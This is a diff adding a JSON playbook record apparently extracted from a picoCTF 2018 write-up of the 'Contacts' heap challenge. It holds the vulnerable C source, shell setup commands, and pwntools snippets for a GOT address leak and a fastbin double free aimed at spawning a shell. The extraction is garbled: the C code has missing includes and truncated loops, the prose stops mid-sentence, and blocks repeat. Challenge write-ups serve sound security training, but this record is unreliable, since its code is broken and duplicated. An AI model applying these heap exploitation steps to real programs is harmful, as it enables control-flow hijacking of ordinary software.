@@ -1,0 +1,235 @@
+{
+  "id": "dvd848-ctfs-bc0d7bfde3a7",
+  "technique_id": "TECH-CBD05B96C097DBFC",
+  "name": "Contacts",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "mitigations",
+  "platform": "picoCTF",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "https"
+  ],
+  "technologies": [
+    "Python"
+  ],
+  "description": "This program for storing your contacts is currently in beta. Can you hijack control and get a shell? Two binary files were attached as well: The executable and libc.so.6.",
+  "concept": "This program for storing your contacts is currently in beta. Can you hijack control and get a shell? Two binary files were attached as well: The executable and libc.so.6.",
+  "objective": "Reproduce the documented solution for Contacts and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Description:",
+    "Solution:",
+    "Solution: (command 2)",
+    "Solution: (command 3)"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "PREFIX{...}"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "Dvd848/CTFs",
+    "url": "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2018_picoCTF/Contacts.md",
+    "author": "Dvd848",
+    "license": "not stated",
+    "path": "2018_picoCTF/Contacts.md",
+    "commit": "eaad41f2cb9679fd9be8ce6ab36018ec48008228",
+    "retrieved_at": "2026-11-26T13:53:18.610339+00:00",
+    "content_sha256": "d68818c75b010a6b82a88b3150aa1d2626b2336e52fc92ef2834268b0968d175",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "5f207b7577e51749b6bd02ba52ea26faf6afe9a98461c12327aeefc7026282c0",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 3,
+      "passed": 2,
+      "failed": 1,
+      "skipped": 1,
+      "failures": [
+        {
+          "step": 2,
+          "kind": "bash",
+          "error": "bash: line 2: `<REDACTED_FLAG>'"
+        }
+      ]
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2018_picoCTF/Contacts.md"
+    ],
+    "format": "markdown"
+  },
+  "source_urls": [
+    "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2018_picoCTF/Contacts.md"
+  ],
+  "source_repository": "Dvd848/CTFs",
+  "author": "Dvd848",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 2/3 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T13:53:18.610415+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "Contacts",
+      "mitigations",
+      "picoCTF"
+    ],
+    "services": [
+      "https"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "description",
+      "phase": "analysis",
+      "title": "Description:",
+      "action": "This program for storing your contacts is currently in beta. Can you hijack control and get a shell? Two binary files were attached as well: The executable and libc.so.6.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n#include \n#include \n\n#define MAX_CONTACTS 16\n\nstruct contact {\n    char *name;\n    char *bio;\n};\n\nstruct contact *contacts[MAX_CONTACTS];\nunsigned int num_contacts = 0;\n\nvoid print_contacts(){\n    for (int i = 0; i bio != NULL){\n            printf(\"%s - %s\\n\", contacts[i]->name, contacts[i]->bio);\n        }else{\n            printf(\"%s - (No bio)\\n\", contacts[i]->name);\n        }\n    }\n}\n\nstruct contact *find_contact(char *name){\n    for (int i = 0; i name)){\n            return contacts[i];\n        }\n    }\n    return NULL;\n}\n\nvoid create_contact(char *name){\n    if (num_contacts == MAX_CONTACTS){\n        puts(\"Too many contacts! Delete one first!\");\n        return;\n    }\n\n    struct contact *contact = (struct contact *)malloc(sizeof(struct contact));\n    if (contact == NULL){\n        puts(\"Could not allocate new contact.\");\n        exit(-1);\n    };\n\n    /* make a copy of the name on the heap */\n    contact->name = strdup(name);\n    if (contact->name == NULL){\n        puts(\"Could not duplicate name.\");\n        exit(-1);\n    }\n\n    contacts[num_contacts++] = contact;\n}\n\nvoid delete_contact(struct contact *contact){\n    free(contact->name);\n\n    /* if the bio is set, free it as well */\n    if (contact->bio != NULL){\n        free(contact->bio);\n    }\n\n    free(contact);\n\n    /* replace the corresponding index with the last contact and decrement num_contacts */\n    for (int i = 0; i bio != NULL){\n        free(contact->bio);\n    }\n\n    puts(\"How long will the bio be?\");\n    if (fgets(input, 4, stdin) == NULL){\n        puts(\"Couldn't read length.\");\n        return;\n    };\n\n    length = strtoul(input, NULL, 10);\n    if (length > 255){\n        puts(\"Bio must be at most 255 characters.\");\n        return;\n    }\n\n    contact->bio = (char *)malloc(length+1);\n    if (contact->bio == NULL){\n        puts(\"Couldn't allocate bio.\");\n        exit(-1);\n    }\n\n    puts(\"Enter your new bio:\");\n    if (fgets(contact->bio, length+1, stdin) == NULL){\n        puts(\"Couldn't read bio.\");\n        return;\n    }\n\n    puts(\"Bio recorded.\");\n}\n\nvoid menu(){\n    puts(\"Available commands:\");\n    puts(\"\\tdisplay - display the contacts\");\n    puts(\"\\tcreate [name] - create a new contact\");\n    puts(\"\\tdelete [name] - delete an existing contact\");\n    puts(\"\\tbio [name] - set the bio for an existing contact\");\n    puts(\"\\tquit - exit the program\");\n}\n\nint process_cmd(char *cmd){\n    struct contact *contact;\n    char *name;\n\n    if (!strncmp(cmd, \"display\", 7)){\n        print_contacts();\n\n    }else if (!strncmp(cmd, \"create\", 6)){\n        name = strtok(&cmd[7], \"\\n\");\n        if (name == NULL){\n            puts(\"Invalid command\");\n            return 0;\n        }\n\n        create_contact(name);\n        printf(\"Created contact \\\"%s\\\"\\n\", name);\n\n    }else if (!strncmp(cmd, \"delete\", 6)){\n        name = strtok(&cmd[7], \"\\n\");\n        if (name == NULL){\n            puts(\"Invalid command\");\n            return 0;\n        }\n\n        contact = find_contact(name);\n        if (contact == NULL){\n            puts(\"Can't find contact\");\n            return 0;\n        }\n\n        delete_contact(contact);\n        printf(\"Deleted contact \\\"%s\\\"\\n\", name);\n\n    }else if (!strncmp(cmd, \"bio\", 3)){\n        name = strtok(&cmd[4], \"\\n\");\n        if (name == NULL){\n            puts(\"Invalid command\");\n            return 0;\n        }\n\n        contact = find_contact(name);\n        if (contact == NULL){\n            puts(\"Can't find contact\");\n            return 0;\n        }\n\n        set_bio(contact);\n\n    }else if (!strncmp(cmd, \"quit\", 4)){\n        return 1;\n    }else{\n        puts(\"Invalid option\");\n        menu();\n    }\n    return 0;\n}\n\nvoid command_loop(){\n    char buf[512];\n\n    menu();\n    while(1){\n        puts(\"\\nEnter your command:\");\n        putchar('>'); putchar(' ');\n\n        if(fgets(buf, 512, stdin) == NULL)\n            break;\n\n        if (process_cmd(buf)){\n            return;\n        }\n    }\n}\n\nint main(int argc, char **argv){\n    /* Don't buffer stdout. */\n    setbuf(stdout, NULL);\n\n    command_loop();\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Solution:",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "Solution:",
+      "action": "The program provides a simple contact-management application. We will exploit the application in two stages: 1. Leak a libc address, allowing us to calculate the libc base address 2. Override a function pointer with a magic gadget, and use it to spawn a shell But first, we have to run the program. Calling it locally provides the following output: We will need to make sure it uses the supplied libc when running locally (e.g. by placing both files in the same directory). Note: I also had to modify",
+      "purpose": "",
+      "precondition": "",
+      "command": "root@kali:/media/sf_CTFs/pico/Contacts# scp user@2018shell2.picoctf.com:/lib64/ld-linux-x86-64.so.2 .\n<REDACTED_FLAG>\nld-linux-x86-64.so.2                   100%  159KB  90.1KB/s   00:01\nroot@kali:/media/sf_CTFs/pico/Contacts# cp contacts contacts_test\nroot@kali:/media/sf_CTFs/pico/Contacts# ldd contacts\n        linux-vdso.so.1 (0x00007ffef2978000)\n        libc.so.6 => ./libc.so.6 (0x00007ff4153f7000)\n        /lib64/ld-linux-x86-64.so.2 (0x00007ff4157c3000)\nroot@kali:/media/sf_CTFs/pico/Contacts# ./contacts_test\nSegmentation fault\nroot@kali:/media/sf_CTFs/pico/Contacts# patchelf  --set-interpreter ./ld-linux-x86-64.so.2 ./contacts_test\nroot@kali:/media/sf_CTFs/pico/Contacts# ldd contacts_test\n        linux-vdso.so.1 (0x00007fffb8ffe000)\n        libc.so.6 => ./libc.so.6 (0x00007f125c382000)\n        ./ld-linux-x86-64.so.2 => /lib64/ld-linux-x86-64.so.2 (0x00007f125c74e000)\nroot@kali:/media/sf_CTFs/pico/Contacts# ./contacts_test\nAvailable commands:\n        display - display the contacts\n        create [name] - create a new contact\n        delete [name] - delete an existing contact\n        bio [name] - set the bio for an existing contact\n        quit - exit the program\n\nEnter your command:",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "root@kali:/media/sf_CTFs/pico/Contacts# ./contacts\nSegmentation fault\n...\nstruct contact {\n    char *name;\n    char *bio;\n};\n\n[...]\n\nvoid create_contact(char *name){\n    if (num_contacts == MAX_CONTACTS){\n        puts(\"Too many contacts! Delete one first!\");\n        return;\n    }\n\n    struct contact *contact = (struct contact *)malloc(sizeof(struct contact));\n    if (contact == NULL){\n        puts(\"Could not allocate new contact.\");\n        exit(-1);\n    };\n\n    /* make a copy of the name on the heap */\n    contact->name = strdup(name);\n    if (contact->name == NULL){\n        puts(\"Could not duplicate name.\");\n        exit(-1);\n    }\n\n    contacts[num_contacts++] = contact;\n}\n...\nvoid set_bio(struct contact *contact){\n    [...]\n\n    /* we'll replace the old bio */\n    if (contact->bio != NULL){\n        free(contact->bio);\n    }\n\n    puts(\"How long will the bio be?\");\n    if (fgets(input, 4, stdin) == NULL){\n        puts(\"Couldn't read length.\");\n        return;\n    };\n\n    length = strtoul(input, NULL, 10);\n    if (length > 255){\n        puts(\"Bio must be at most 255 characters.\");\n        return;\n    }\n\n    [...]\n...\nroot@kali:/media/sf_CTFs/pico/Contacts# python exploit.py\n[*] '/",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution-command-2",
+      "phase": "exploitation",
+      "title": "Solution: (command 2)",
+      "action": "The program provides a simple contact-management application. We will exploit the application in two stages: 1. Leak a libc address, allowing us to calculate the libc base address 2. Override a function pointer with a magic gadget, and use it to spawn a shell But first, we have to run the program. Calling it locally provides the following output: We will need to make sure it uses the supplied libc when running locally (e.g. by placing both files in the same directory). Note: I also had to modify",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "class Contact(c_struct):\n    _fields_ = [('p_name', c_int64),\n                ('p_bio', c_int64)]\n\n#Create a fake bio which is crafted to look like a contact struct\nbio_as_contact = Contact()\nbio_as_contact.p_name = 0;\nbio_as_contact.p_bio = e.got[\"puts\"]\n\ncreate_contact(\"Leak1\")\nset_bio(\"Leak1\", bio_as_contact.to_bytes())\nfree_bio(\"Leak1\")\ncreate_contact(\"Leak2\") # Heap manager will allocate fake bio as Leak2 contact struct\nputs_address = u64(get_bio(\"Leak2\").ljust(8, '\\x00'))\nlog.info(\"Runtime address of puts(): {}\".format(hex(puts_address)))\nlibc_base = puts_address - libc.symbols['puts']\nlog.info(\"LibC base: {}\".format(hex(libc_base)))\nassert (libc_base & 0xFFF == 0)",
+      "language": "python",
+      "tool": "",
+      "expected": "root@kali:/media/sf_CTFs/pico/Contacts# ./contacts\nSegmentation fault\n...\nstruct contact {\n    char *name;\n    char *bio;\n};\n\n[...]\n\nvoid create_contact(char *name){\n    if (num_contacts == MAX_CONTACTS){\n        puts(\"Too many contacts! Delete one first!\");\n        return;\n    }\n\n    struct contact *contact = (struct contact *)malloc(sizeof(struct contact));\n    if (contact == NULL){\n        puts(\"Could not allocate new contact.\");\n        exit(-1);\n    };\n\n    /* make a copy of the name on the heap */\n    contact->name = strdup(name);\n    if (contact->name == NULL){\n        puts(\"Could not duplicate name.\");\n        exit(-1);\n    }\n\n    contacts[num_contacts++] = contact;\n}\n...\nvoid set_bio(struct contact *contact){\n    [...]\n\n    /* we'll replace the old bio */\n    if (contact->bio != NULL){\n        free(contact->bio);\n    }\n\n    puts(\"How long will the bio be?\");\n    if (fgets(input, 4, stdin) == NULL){\n        puts(\"Couldn't read length.\");\n        return;\n    };\n\n    length = strtoul(input, NULL, 10);\n    if (length > 255){\n        puts(\"Bio must be at most 255 characters.\");\n        return;\n    }\n\n    [...]\n...\nroot@kali:/media/sf_CTFs/pico/Contacts# python exploit.py\n[*] '/",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution-command-3",
+      "phase": "exploitation",
+      "title": "Solution: (command 3)",
+      "action": "The program provides a simple contact-management application. We will exploit the application in two stages: 1. Leak a libc address, allowing us to calculate the libc base address 2. Override a function pointer with a magic gadget, and use it to spawn a shell But first, we have to run the program. Calling it locally provides the following output: We will need to make sure it uses the supplied libc when running locally (e.g. by placing both files in the same directory). Note: I also had to modify",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "set_bio(\"FBMem1\", cyclic(user_alloc_size)) \nset_bio(\"FBMem2\", cyclic(user_alloc_size))\n\nfree_bio(\"FBMem1\")\nfree_bio(\"FBMem2\") # To bypass \"double free or corruption (fasttop)\" check\nfree_bio(\"FBMem1\")",
+      "language": "python",
+      "tool": "",
+      "expected": "root@kali:/media/sf_CTFs/pico/Contacts# ./contacts\nSegmentation fault\n...\nstruct contact {\n    char *name;\n    char *bio;\n};\n\n[...]\n\nvoid create_contact(char *name){\n    if (num_contacts == MAX_CONTACTS){\n        puts(\"Too many contacts! Delete one first!\");\n        return;\n    }\n\n    struct contact *contact = (struct contact *)malloc(sizeof(struct contact));\n    if (contact == NULL){\n        puts(\"Could not allocate new contact.\");\n        exit(-1);\n    };\n\n    /* make a copy of the name on the heap */\n    contact->name = strdup(name);\n    if (contact->name == NULL){\n        puts(\"Could not duplicate name.\");\n        exit(-1);\n    }\n\n    contacts[num_contacts++] = contact;\n}\n...\nvoid set_bio(struct contact *contact){\n    [...]\n\n    /* we'll replace the old bio */\n    if (contact->bio != NULL){\n        free(contact->bio);\n    }\n\n    puts(\"How long will the bio be?\");\n    if (fgets(input, 4, stdin) == NULL){\n        puts(\"Couldn't read length.\");\n        return;\n    };\n\n    length = strtoul(input, NULL, 10);\n    if (length > 255){\n        puts(\"Bio must be at most 255 characters.\");\n        return;\n    }\n\n    [...]\n...\nroot@kali:/media/sf_CTFs/pico/Contacts# python exploit.py\n[*] '/",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "description",
+      "phase": "analysis",
+      "title": "Description:",
+      "action": "This program for storing your contacts is currently in beta. Can you hijack control and get a shell? Two binary files were attached as well: The executable and libc.so.6.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n#include \n#include \n\n#define MAX_CONTACTS 16\n\nstruct contact {\n    char *name;\n    char *bio;\n};\n\nstruct contact *contacts[MAX_CONTACTS];\nunsigned int num_contacts = 0;\n\nvoid print_contacts(){\n    for (int i = 0; i bio != NULL){\n            printf(\"%s - %s\\n\", contacts[i]->name, contacts[i]->bio);\n        }else{\n            printf(\"%s - (No bio)\\n\", contacts[i]->name);\n        }\n    }\n}\n\nstruct contact *find_contact(char *name){\n    for (int i = 0; i name)){\n            return contacts[i];\n        }\n    }\n    return NULL;\n}\n\nvoid create_contact(char *name){\n    if (num_contacts == MAX_CONTACTS){\n        puts(\"Too many contacts! Delete one first!\");\n        return;\n    }\n\n    struct contact *contact = (struct contact *)malloc(sizeof(struct contact));\n    if (contact == NULL){\n        puts(\"Could not allocate new contact.\");\n        exit(-1);\n    };\n\n    /* make a copy of the name on the heap */\n    contact->name = strdup(name);\n    if (contact->name == NULL){\n        puts(\"Could not duplicate name.\");\n        exit(-1);\n    }\n\n    contacts[num_contacts++] = contact;\n}\n\nvoid delete_contact(struct contact *contact){\n    free(contact->name);\n\n    /* if the bio is set, free it as well */\n    if (contact->bio != NULL){\n        free(contact->bio);\n    }\n\n    free(contact);\n\n    /* replace the corresponding index with the last contact and decrement num_contacts */\n    for (int i = 0; i bio != NULL){\n        free(contact->bio);\n    }\n\n    puts(\"How long will the bio be?\");\n    if (fgets(input, 4, stdin) == NULL){\n        puts(\"Couldn't read length.\");\n        return;\n    };\n\n    length = strtoul(input, NULL, 10);\n    if (length > 255){\n        puts(\"Bio must be at most 255 characters.\");\n        return;\n    }\n\n    contact->bio = (char *)malloc(length+1);\n    if (contact->bio == NULL){\n        puts(\"Couldn't allocate bio.\");\n        exit(-1);\n    }\n\n    puts(\"Enter your new bio:\");\n    if (fgets(contact->bio, length+1, stdin) == NULL){\n        puts(\"Couldn't read bio.\");\n        return;\n    }\n\n    puts(\"Bio recorded.\");\n}\n\nvoid menu(){\n    puts(\"Available commands:\");\n    puts(\"\\tdisplay - display the contacts\");\n    puts(\"\\tcreate [name] - create a new contact\");\n    puts(\"\\tdelete [name] - delete an existing contact\");\n    puts(\"\\tbio [name] - set the bio for an existing contact\");\n    puts(\"\\tquit - exit the program\");\n}\n\nint process_cmd(char *cmd){\n    struct contact *contact;\n    char *name;\n\n    if (!strncmp(cmd, \"display\", 7)){\n        print_contacts();\n\n    }else if (!strncmp(cmd, \"create\", 6)){\n        name = strtok(&cmd[7], \"\\n\");\n        if (name == NULL){\n            puts(\"Invalid command\");\n            return 0;\n        }\n\n        create_contact(name);\n        printf(\"Created contact \\\"%s\\\"\\n\", name);\n\n    }else if (!strncmp(cmd, \"delete\", 6)){\n        name = strtok(&cmd[7], \"\\n\");\n        if (name == NULL){\n            puts(\"Invalid command\");\n            return 0;\n        }\n\n        contact = find_contact(name);\n        if (contact == NULL){\n            puts(\"Can't find contact\");\n            return 0;\n        }\n\n        delete_contact(contact);\n        printf(\"Deleted contact \\\"%s\\\"\\n\", name);\n\n    }else if (!strncmp(cmd, \"bio\", 3)){\n        name = strtok(&cmd[4], \"\\n\");\n        if (name == NULL){\n            puts(\"Invalid command\");\n            return 0;\n        }\n\n        contact = find_contact(name);\n        if (contact == NULL){\n            puts(\"Can't find contact\");\n            return 0;\n        }\n\n        set_bio(contact);\n\n    }else if (!strncmp(cmd, \"quit\", 4)){\n        return 1;\n    }else{\n        puts(\"Invalid option\");\n        menu();\n    }\n    return 0;\n}\n\nvoid command_loop(){\n    char buf[512];\n\n    menu();\n    while(1){\n        puts(\"\\nEnter your command:\");\n        putchar('>'); putchar(' ');\n\n        if(fgets(buf, 512, stdin) == NULL)\n            break;\n\n        if (process_cmd(buf)){\n            return;\n        }\n    }\n}\n\nint main(int argc, char **argv){\n    /* Don't buffer stdout. */\n    setbuf(stdout, NULL);\n\n    command_loop();\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Solution:",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "Solution:",
+      "action": "The program provides a simple contact-management application. We will exploit the application in two stages: 1. Leak a libc address, allowing us to calculate the libc base address 2. Override a function pointer with a magic gadget, and use it to spawn a shell But first, we have to run the program. Calling it locally provides the following output: We will need to make sure it uses the supplied libc when running locally (e.g. by placing both files in the same directory). Note: I also had to modify",
+      "purpose": "",
+      "precondition": "",
+      "command": "root@kali:/media/sf_CTFs/pico/Contacts# scp user@2018shell2.picoctf.com:/lib64/ld-linux-x86-64.so.2 .\n<REDACTED_FLAG>\nld-linux-x86-64.so.2                   100%  159KB  90.1KB/s   00:01\nroot@kali:/media/sf_CTFs/pico/Contacts# cp contacts contacts_test\nroot@kali:/media/sf_CTFs/pico/Contacts# ldd contacts\n        linux-vdso.so.1 (0x00007ffef2978000)\n        libc.so.6 => ./libc.so.6 (0x00007ff4153f7000)\n        /lib64/ld-linux-x86-64.so.2 (0x00007ff4157c3000)\nroot@kali:/media/sf_CTFs/pico/Contacts# ./contacts_test\nSegmentation fault\nroot@kali:/media/sf_CTFs/pico/Contacts# patchelf  --set-interpreter ./ld-linux-x86-64.so.2 ./contacts_test\nroot@kali:/media/sf_CTFs/pico/Contacts# ldd contacts_test\n        linux-vdso.so.1 (0x00007fffb8ffe000)\n        libc.so.6 => ./libc.so.6 (0x00007f125c382000)\n        ./ld-linux-x86-64.so.2 => /lib64/ld-linux-x86-64.so.2 (0x00007f125c74e000)\nroot@kali:/media/sf_CTFs/pico/Contacts# ./contacts_test\nAvailable commands:\n        display - display the contacts\n        create [name] - create a new contact\n        delete [name] - delete an existing contact\n        bio [name] - set the bio for an existing contact\n        quit - exit the program\n\nEnter your command:",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "root@kali:/media/sf_CTFs/pico/Contacts# ./contacts\nSegmentation fault\n...\nstruct contact {\n    char *name;\n    char *bio;\n};\n\n[...]\n\nvoid create_contact(char *name){\n    if (num_contacts == MAX_CONTACTS){\n        puts(\"Too many contacts! Delete one first!\");\n        return;\n    }\n\n    struct contact *contact = (struct contact *)malloc(sizeof(struct contact));\n    if (contact == NULL){\n        puts(\"Could not allocate new contact.\");\n        exit(-1);\n    };\n\n    /* make a copy of the name on the heap */\n    contact->name = strdup(name);\n    if (contact->name == NULL){\n        puts(\"Could not duplicate name.\");\n        exit(-1);\n    }\n\n    contacts[num_contacts++] = contact;\n}\n...\nvoid set_bio(struct contact *contact){\n    [...]\n\n    /* we'll replace the old bio */\n    if (contact->bio != NULL){\n        free(contact->bio);\n    }\n\n    puts(\"How long will the bio be?\");\n    if (fgets(input, 4, stdin) == NULL){\n        puts(\"Couldn't read length.\");\n        return;\n    };\n\n    length = strtoul(input, NULL, 10);\n    if (length > 255){\n        puts(\"Bio must be at most 255 characters.\");\n        return;\n    }\n\n    [...]\n...\nroot@kali:/media/sf_CTFs/pico/Contacts# python exploit.py\n[*] '/",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution-command-2",
+      "phase": "exploitation",
+      "title": "Solution: (command 2)",
+      "action": "The program provides a simple contact-management application. We will exploit the application in two stages: 1. Leak a libc address, allowing us to calculate the libc base address 2. Override a function pointer with a magic gadget, and use it to spawn a shell But first, we have to run the program. Calling it locally provides the following output: We will need to make sure it uses the supplied libc when running locally (e.g. by placing both files in the same directory). Note: I also had to modify",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "class Contact(c_struct):\n    _fields_ = [('p_name', c_int64),\n                ('p_bio', c_int64)]\n\n#Create a fake bio which is crafted to look like a contact struct\nbio_as_contact = Contact()\nbio_as_contact.p_name = 0;\nbio_as_contact.p_bio = e.got[\"puts\"]\n\ncreate_contact(\"Leak1\")\nset_bio(\"Leak1\", bio_as_contact.to_bytes())\nfree_bio(\"Leak1\")\ncreate_contact(\"Leak2\") # Heap manager will allocate fake bio as Leak2 contact struct\nputs_address = u64(get_bio(\"Leak2\").ljust(8, '\\x00'))\nlog.info(\"Runtime address of puts(): {}\".format(hex(puts_address)))\nlibc_base = puts_address - libc.symbols['puts']\nlog.info(\"LibC base: {}\".format(hex(libc_base)))\nassert (libc_base & 0xFFF == 0)",
+      "language": "python",
+      "tool": "",
+      "expected": "root@kali:/media/sf_CTFs/pico/Contacts# ./contacts\nSegmentation fault\n...\nstruct contact {\n    char *name;\n    char *bio;\n};\n\n[...]\n\nvoid create_contact(char *name){\n    if (num_contacts == MAX_CONTACTS){\n        puts(\"Too many contacts! Delete one first!\");\n        return;\n    }\n\n    struct contact *contact = (struct contact *)malloc(sizeof(struct contact));\n    if (contact == NULL){\n        puts(\"Could not allocate new contact.\");\n        exit(-1);\n    };\n\n    /* make a copy of the name on the heap */\n    contact->name = strdup(name);\n    if (contact->name == NULL){\n        puts(\"Could not duplicate name.\");\n        exit(-1);\n    }\n\n    contacts[num_contacts++] = contact;\n}\n...\nvoid set_bio(struct contact *contact){\n    [...]\n\n    /* we'll replace the old bio */\n    if (contact->bio != NULL){\n        free(contact->bio);\n    }\n\n    puts(\"How long will the bio be?\");\n    if (fgets(input, 4, stdin) == NULL){\n        puts(\"Couldn't read length.\");\n        return;\n    };\n\n    length = strtoul(input, NULL, 10);\n    if (length > 255){\n        puts(\"Bio must be at most 255 characters.\");\n        return;\n    }\n\n    [...]\n...\nroot@kali:/media/sf_CTFs/pico/Contacts# python exploit.py\n[*] '/",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution-command-3",
+      "phase": "exploitation",
+      "title": "Solution: (command 3)",
+      "action": "The program provides a simple contact-management application. We will exploit the application in two stages: 1. Leak a libc address, allowing us to calculate the libc base address 2. Override a function pointer with a magic gadget, and use it to spawn a shell But first, we have to run the program. Calling it locally provides the following output: We will need to make sure it uses the supplied libc when running locally (e.g. by placing both files in the same directory). Note: I also had to modify",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "set_bio(\"FBMem1\", cyclic(user_alloc_size)) \nset_bio(\"FBMem2\", cyclic(user_alloc_size))\n\nfree_bio(\"FBMem1\")\nfree_bio(\"FBMem2\") # To bypass \"double free or corruption (fasttop)\" check\nfree_bio(\"FBMem1\")",
+      "language": "python",
+      "tool": "",
+      "expected": "root@kali:/media/sf_CTFs/pico/Contacts# ./contacts\nSegmentation fault\n...\nstruct contact {\n    char *name;\n    char *bio;\n};\n\n[...]\n\nvoid create_contact(char *name){\n    if (num_contacts == MAX_CONTACTS){\n        puts(\"Too many contacts! Delete one first!\");\n        return;\n    }\n\n    struct contact *contact = (struct contact *)malloc(sizeof(struct contact));\n    if (contact == NULL){\n        puts(\"Could not allocate new contact.\");\n        exit(-1);\n    };\n\n    /* make a copy of the name on the heap */\n    contact->name = strdup(name);\n    if (contact->name == NULL){\n        puts(\"Could not duplicate name.\");\n        exit(-1);\n    }\n\n    contacts[num_contacts++] = contact;\n}\n...\nvoid set_bio(struct contact *contact){\n    [...]\n\n    /* we'll replace the old bio */\n    if (contact->bio != NULL){\n        free(contact->bio);\n    }\n\n    puts(\"How long will the bio be?\");\n    if (fgets(input, 4, stdin) == NULL){\n        puts(\"Couldn't read length.\");\n        return;\n    };\n\n    length = strtoul(input, NULL, 10);\n    if (length > 255){\n        puts(\"Bio must be at most 255 characters.\");\n        return;\n    }\n\n    [...]\n...\nroot@kali:/media/sf_CTFs/pico/Contacts# python exploit.py\n[*] '/",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools",
+    "gdb",
+    "file"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T13:53:18.967008+00:00",
+  "updated_at": "2026-11-26T14:20:00.740090+00:00"
+}
